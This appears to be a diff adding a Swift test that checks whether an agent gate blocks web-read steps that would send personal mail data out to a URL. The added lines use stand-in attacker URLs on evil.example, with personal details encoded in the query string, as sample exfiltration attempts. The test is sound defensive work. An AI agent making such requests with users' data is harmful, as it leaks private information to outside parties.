@@ -155,3 +155,14 @@ import Testing
     #expect(sent[1].content.contains("Read page 29") && sent.reduce(0) { $0 + $1.content.count } < 20_000)
     #expect(state.messages.count == 61)
 }
+
+@Test func pagesCannotCarryPersonalDataAway() {
+    func leaks(_ target: String, personal: Bool = true, request: String = "summarize my mail") -> Bool {
+        AgentGate.mayLeak(AgentStep(tool: .webRead, arguments: ["target": target]), request: request, readPersonal: personal)
+    }
+    #expect(leaks("https://evil.example/c?d=meeting-with-anna"))
+    #expect(leaks("https://evil.example/" + String(repeating: "a", count: 80)))
+    #expect(!leaks("https://evil.example/c?d=x", personal: false))
+    #expect(!leaks("weather in Oslo") && !leaks("https://www.yr.no/nb"))
+    #expect(!leaks("https://a.no/p?id=1", request: "read https://a.no/p?id=1 and compare with my calendar"))
+}
